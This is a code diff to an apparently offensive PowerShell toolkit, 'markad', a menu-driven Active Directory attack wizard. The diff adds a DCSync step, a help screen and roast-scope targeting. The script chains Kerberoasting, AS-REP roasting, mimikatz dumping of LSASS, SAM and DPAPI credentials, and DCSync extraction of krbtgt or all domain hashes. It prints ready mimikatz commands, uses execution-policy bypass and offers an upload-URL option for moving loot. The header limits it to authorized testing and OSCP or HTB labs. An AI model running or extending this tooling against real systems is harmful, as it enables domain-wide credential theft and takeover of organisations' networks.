@@ -1,11 +1,12 @@
 <#
     markad.ps1  --  one-stop AD attack wizard: numbered menu, Full Auto chain, "what's next"
     Orchestrates markroast (Kerberoasting + AS-REP roasting), markkatz
-    (LSASS/SAM/DPAPI via mimikatz), and markpeas-win (local privesc) behind a
-    single numbered menu -- pick [1] Full Auto to chain everything, or run
-    any step on its own. Tracks what's been run, cracked, and dumped across
-    the session and suggests the next move each time the menu redraws,
-    instead of you re-deriving it from scattered output.
+    (LSASS/SAM/DPAPI + DCSync via mimikatz), and markpeas-win (local privesc)
+    behind a single numbered menu -- pick [1] Full Auto to chain everything
+    (recon -> creds -> domain-wide DCSync -> privesc), or run any step on its
+    own. Tracks what's been run, cracked, and dumped across the session and
+    suggests the next move each time the menu redraws, instead of you
+    re-deriving it from scattered output.
 
         Authorized security testing / OSCP / HTB lab use only.
 
@@ -38,6 +39,8 @@ param(
     [switch]$Auto,
     [switch]$Wizard,
     [switch]$Man,
+    [Alias("h")]
+    [switch]$Help,
     [switch]$NoColor,
     [string]$Wordlist,
     [string]$UploadUrl,
@@ -85,6 +88,60 @@ function Resolve-Sibling($explicit, $name, $siblingFolder) {
     $sibling = Join-Path (Split-Path -Parent $PSScriptRoot) "$siblingFolder\$name.ps1"
     if (Test-Path $sibling) { return $sibling }
     return $null
+}
+
+# ================================================================= -Help ======
+# Checked before anything else -- no tool resolution, no domain/admin checks,
+# nothing touched. Works standalone even with zero sub-tools present.
+if ($Help) {
+    Write-Host (MAG "  ==== markad :: one-stop AD attack wizard -- help ====")
+    Write-Host ""
+    Write-Host "  Kerberoast + AS-REP roast + LSASS/SAM/DPAPI creds + local privesc,"
+    Write-Host "  behind one numbered menu. Authorized security testing / OSCP / HTB only."
+    Write-Host ""
+    Write-Host (CYN "  USAGE")
+    Write-Host "    powershell -ep bypass -f markad.ps1                     numbered menu"
+    Write-Host "    powershell -ep bypass -f markad.ps1 -Auto               Full Auto chain, no prompts"
+    Write-Host "    powershell -ep bypass -f markad.ps1 -Wizard              force the menu (e.g. piped stdin)"
+    Write-Host "    powershell -ep bypass -f markad.ps1 -Man                 print manual commands, run nothing"
+    Write-Host "    powershell -ep bypass -f markad.ps1 -Help                this screen"
+    Write-Host ""
+    Write-Host (CYN "  MENU")
+    Write-Host "    [1] Full Auto        Kerberoast -> AS-REP -> creds (if admin) -> DCSync -> privesc, chained"
+    Write-Host "    [2] Kerberoast only  SPN accounts; sub-prompt for all / admincount=1 / single user"
+    Write-Host "    [3] AS-REP roast     DontRequirePreauth accounts, no creds needed at all"
+    Write-Host "    [4] Credential dump  LSASS/SAM/DPAPI via mimikatz, needs local admin"
+    Write-Host "    [5] Local privesc    markpeas-win.ps1 enumeration"
+    Write-Host "    [6] DCSync           domain-wide hash dump; needs DA/replication rights, NOT local admin"
+    Write-Host "    [0] Summary + exit"
+    Write-Host ""
+    Write-Host (CYN "  OPTIONS")
+    # Unary comma (,@(...)) on each row is required -- without it PowerShell
+    # flattens the array-of-pairs into one flat list of strings when @()
+    # collects statement output, silently turning $o[0]/$o[1] into character
+    # indexing on a single string instead of the intended two-element pair.
+    $opts = @(
+        ,@("-Wizard",            "Force the numbered menu even if auto-detected non-interactive")
+        ,@("-Auto",              "Skip the menu; run the Full Auto chain once, no prompts")
+        ,@("-Man",               "Print the manual command sequence only; run nothing")
+        ,@("-Help, -h",          "This screen")
+        ,@("-Wordlist <path>",   "Passed to markroast/markkatz for hash cracking, if hashcat is on this box")
+        ,@("-UploadUrl <url>",   "Print ready-to-paste 'iwr -Method Put' transfer commands using this URL")
+        ,@("-RubeusPath <path>", "Path to Rubeus.exe (auto-discovered under C:\Tools if omitted)")
+        ,@("-MimikatzPath <path>", "Path to mimikatz.exe (auto-discovered under C:\Tools if omitted)")
+        ,@("-RoastScript <path>", "Override where markroast.ps1 lives")
+        ,@("-KatzScript <path>", "Override where markkatz.ps1 lives")
+        ,@("-PeasScript <path>", "Override where markpeas-win.ps1 lives (optional)")
+        ,@("-OutDir <path>",     "Where markad's intermediate JSON files land (default: current dir)")
+        ,@("-NoColor",           "Disable ANSI colour")
+    )
+    foreach ($o in $opts) {
+        Write-Host ("    {0,-22}{1}" -f $o[0], $o[1])
+    }
+    Write-Host ""
+    Write-Host (DIM "  markroast.ps1 / markkatz.ps1 / markpeas-win.ps1 are expected next to this")
+    Write-Host (DIM "  script, or at ..\markroast\, ..\markkatz\, ..\markpeas-win\ (this repo's layout).")
+    exit 0
 }
 
 Write-Host (MAG "  ==== markad :: one-stop AD attack wizard ====")
@@ -166,6 +223,10 @@ if ($Man) {
     Write-Host "  $mp `"privilege::debug`" `"sekurlsa::logonpasswords`" `"lsadump::sam`" `"sekurlsa::dpapi`" `"exit`""
     Write-Host (DIM "  If this errors with 'Access is denied' / RtlAdjustPrivilege, you are not local admin yet.")
     Write-Host ""
+    Write-Host (CYN "-- DCSync -- needs DA/replication rights on YOUR domain identity, NOT local admin --")
+    Write-Host "  $mp `"lsadump::dcsync /user:krbtgt`" `"exit`""
+    Write-Host (DIM "  Swap /user:krbtgt for any account, or /all /csv for the whole domain (large output).")
+    Write-Host ""
     Write-Host (CYN "-- Not admin yet? Escalate or lateral-move first --")
     $pp = if ($PeasScript) { $PeasScript } else { "markpeas-win.ps1" }
     Write-Host "  whoami /priv"
@@ -184,7 +245,8 @@ $katzJson  = Join-Path $OutDir "markad_katz.json"
 $script:crackedAccounts = @()
 $script:uncrackedByMode = @{}
 $script:katzHits = 0
-$script:ran = @{ roast = $false; asrep = $false; creds = $false; peas = $false }
+$script:dcsyncHits = 0
+$script:ran = @{ roast = $false; asrep = $false; creds = $false; dcsync = $false; peas = $false }
 
 # Shared by both the Kerberoast and AS-REP roast passes -- reads markroast's
 # JSON back and folds cracked/uncracked accounts into the script-scoped
@@ -242,21 +304,47 @@ function Invoke-KerberoastStep {
         Write-Host (DIM "      No SPN accounts doesn't mean no Kerberoasting path: also try [3] AS-REP roasting.")
         return
     }
-    if (Confirm "Proceed to request + crack tickets for all Kerberoastable accounts?") {
-        $script:ran.roast = $true
-        $roastFull = $roastCommon.Clone()
-        $roastFull.Scope = "all"
-        $roastFull.Json = $roastJson
-        if ($Wordlist) { $roastFull.Wordlist = $Wordlist }
-        try {
-            & $RoastScript @roastFull -Auto
-        } catch {
-            Write-Host (RED "  [x] markroast -Scope all threw an error: $($_.Exception.Message)")
+
+    # Scope sub-prompt (interactive only) -- markad used to always sweep
+    # "all" accounts with no way to target admincount=1 or a single named
+    # account from the menu, even though markroast's own -Wizard offers
+    # exactly that. Non-interactive (-Auto or piped) keeps the old silent
+    # default of "all" so that path stays byte-for-byte unchanged.
+    $roastScope = "all"
+    $roastUser = $null
+    if ($Interactive) {
+        Write-Host ""
+        Write-Host "  Which accounts do you want to roast?"
+        Write-Host "    [1] All Kerberoastable accounts (default)"
+        Write-Host "    [2] admincount=1 only (high-value targets)"
+        Write-Host "    [3] Single named account"
+        Write-Host "    [0] Skip roasting for now"
+        $scopeChoice = Read-Host "  Choice [1]"
+        switch ($scopeChoice) {
+            "2" { $roastScope = "admin" }
+            "3" { $roastScope = "user"; $roastUser = Read-Host "  SamAccountName to roast" }
+            "0" { $roastScope = $null }
+            default { $roastScope = "all" }
         }
-        Merge-RoastResult $roastJson
-    } else {
-        Write-Host (DIM "  Skipped full roast. Re-run any time: powershell -ep bypass -f `"$RoastScript`" -Scope all -Wordlist <wordlist>")
     }
+
+    if (-not $roastScope) {
+        Write-Host (DIM "  Skipped full roast. Re-run any time: powershell -ep bypass -f `"$RoastScript`" -Scope all -Wordlist <wordlist>")
+        return
+    }
+
+    $script:ran.roast = $true
+    $roastFull = $roastCommon.Clone()
+    $roastFull.Scope = $roastScope
+    if ($roastUser) { $roastFull.User = $roastUser }
+    $roastFull.Json = $roastJson
+    if ($Wordlist) { $roastFull.Wordlist = $Wordlist }
+    try {
+        & $RoastScript @roastFull -Auto
+    } catch {
+        Write-Host (RED "  [x] markroast -Scope $roastScope threw an error: $($_.Exception.Message)")
+    }
+    Merge-RoastResult $roastJson
 }
 
 function Invoke-AsrepStep {
@@ -330,6 +418,47 @@ function Invoke-CredsStep {
     }
 }
 
+function Invoke-DcsyncStep {
+    if (-not $KatzScript) { return }
+    Step "DCSync -- domain-wide hash dump (needs DA/replication rights, NOT local admin)"
+    Write-Host (DIM "  This is independent of local elevation -- it needs YOUR domain identity to have")
+    Write-Host (DIM "  replication rights (Domain Admins, or a delegated Get-Changes/Get-Changes-All grant).")
+
+    $dcsyncUser = "krbtgt"
+    $dcsyncAll = $false
+    if ($Interactive) {
+        $du = Read-Host "  Username to sync (Enter for krbtgt, or type 'all' for the whole domain) [krbtgt]"
+        if ($du -match '^(?i)all$') { $dcsyncAll = $true } elseif ($du) { $dcsyncUser = $du }
+    }
+    if (-not (Confirm "Run DCSync now?")) {
+        Write-Host (DIM "  Skipped. Re-run any time: powershell -ep bypass -f `"$KatzScript`" -Module dcsync -DcsyncUser $dcsyncUser")
+        return
+    }
+
+    $script:ran.dcsync = $true
+    $dcsyncJson = Join-Path $OutDir "markad_dcsync.json"
+    $dcsyncSplat = @{ Module = "dcsync"; Json = $dcsyncJson }
+    if ($dcsyncAll) { $dcsyncSplat.DcsyncAll = $true } else { $dcsyncSplat.DcsyncUser = $dcsyncUser }
+    if ($MimikatzPath) { $dcsyncSplat.MimikatzPath = $MimikatzPath }
+    if ($NoColor)      { $dcsyncSplat.NoColor = $true }
+    if ($UploadUrl)    { $dcsyncSplat.UploadUrl = $UploadUrl }
+    if ($Wordlist)     { $dcsyncSplat.Wordlist = $Wordlist }
+    try {
+        & $KatzScript @dcsyncSplat -Auto
+    } catch {
+        Write-Host (RED "  [x] markkatz -Module dcsync threw an error: $($_.Exception.Message)")
+        Write-Host (DIM "      Try running it directly to see the full error: powershell -ep bypass -f `"$KatzScript`" -Module dcsync")
+    }
+    if (Test-Path $dcsyncJson) {
+        try {
+            $dcResult = Get-Content -Raw $dcsyncJson | ConvertFrom-Json
+            $script:dcsyncHits = @($dcResult.dcsync).Count
+        } catch {
+            Write-Host (YEL "  [i] Couldn't parse $dcsyncJson back -- see markkatz's own output above for results.")
+        }
+    }
+}
+
 function Invoke-PrivescStep {
     Step "Local privilege escalation enumeration (markpeas-win)"
     if ($isAdmin) {
@@ -371,6 +500,7 @@ function Show-Summary {
     } else {
         Write-Host "  Cred dumping  : not run"
     }
+    Write-Host "  DCSync        : $(if ($script:ran.dcsync) { "ran, $($script:dcsyncHits) account(s)" } else { 'not run' })"
     Write-Host "  Local privesc : $(if ($script:ran.peas) { 'ran' } elseif ($isAdmin) { 'skipped (already elevated)' } else { 'not run' })"
 
     if ($script:uncrackedByMode.Count -gt 0) {
@@ -389,11 +519,14 @@ function Show-Summary {
     }
 
     Write-Host ""
-    if ($script:crackedAccounts.Count -eq 0 -and $script:katzHits -eq 0) {
+    if ($script:crackedAccounts.Count -eq 0 -and $script:katzHits -eq 0 -and $script:dcsyncHits -eq 0) {
         Write-Host (DIM "  Nothing usable recovered this pass. If roasting ran without -Wordlist,")
         Write-Host (DIM "  re-run with -Wordlist <path> to actually crack what was found.")
     } else {
         Write-Host (GRN "  You have usable credentials -- loot them into your report before moving laterally.")
+    }
+    if ($script:dcsyncHits -gt 0) {
+        Write-Host (RED "  DCSync succeeded -- that's domain-wide compromise. Handle/report the krbtgt hash with care.")
     }
     Write-Host ""
     Write-Host (DIM "  markad done.")
@@ -405,6 +538,7 @@ function Show-Summary {
 function Get-Suggestion {
     if (-not $script:ran.roast) { return "[2] Kerberoast first -- free info, no admin needed" }
     if (-not $script:ran.asrep) { return "[3] AS-REP roast -- cheap complementary check, no creds needed at all" }
+    if (-not $script:ran.dcsync) { return "[6] DCSync -- costs nothing to try, needs no local admin, only works if your domain identity already has replication rights" }
     if ($script:crackedAccounts.Count -gt 0 -and -not $isAdmin) {
         return "test your cracked creds for local admin (nxc smb <target> -u <user> -p '<pass>'), or try [5] Local privesc"
     }
@@ -423,11 +557,13 @@ function Show-Menu {
     $m3 = if ($script:ran.asrep) { GRN " [done]" } else { "" }
     $m4 = if ($script:ran.creds) { GRN " [done]" } elseif (-not $isAdmin) { DIM " [needs admin]" } else { "" }
     $m5 = if ($script:ran.peas)  { GRN " [done]" } elseif ($isAdmin) { DIM " [not needed, already admin]" } else { "" }
-    Write-Host "    [1] Full Auto        - Kerberoast -> AS-REP -> creds (if admin) -> privesc, chained$m1"
+    $m6 = if ($script:ran.dcsync) { GRN " [done]" } else { "" }
+    Write-Host "    [1] Full Auto        - Kerberoast -> AS-REP -> creds (if admin) -> DCSync -> privesc, chained$m1"
     Write-Host "    [2] Kerberoast only  - SPN accounts, any domain user$m2"
     Write-Host "    [3] AS-REP roast     - DontRequirePreauth, no creds needed at all$m3"
     Write-Host "    [4] Credential dump  - LSASS/SAM/DPAPI via mimikatz, needs local admin$m4"
     Write-Host "    [5] Local privesc    - markpeas-win.ps1 enumeration$m5"
+    Write-Host "    [6] DCSync           - domain-wide hash dump, needs DA/replication rights (NOT local admin)$m6"
     Write-Host "    [0] Summary + exit"
     Write-Host ""
     Write-Host (YEL "  Suggested next: $(Get-Suggestion)")
@@ -437,6 +573,7 @@ function Invoke-FullAuto {
     Invoke-KerberoastStep
     Invoke-AsrepStep
     Invoke-CredsStep
+    Invoke-DcsyncStep
     Invoke-PrivescStep
 }
 
@@ -460,8 +597,9 @@ if (-not $Wizard -and ($Auto -or -not $Interactive)) {
             "3" { Invoke-AsrepStep }
             "4" { Invoke-CredsStep }
             "5" { Invoke-PrivescStep }
+            "6" { Invoke-DcsyncStep }
             { $_ -in @("0", "q", "quit", "exit", "") } { $exit = $true }
-            default { Write-Host (RED "  [!] invalid option -- pick 0-5") }
+            default { Write-Host (RED "  [!] invalid option -- pick 0-6") }
         }
         if ($exit) { break }
     }
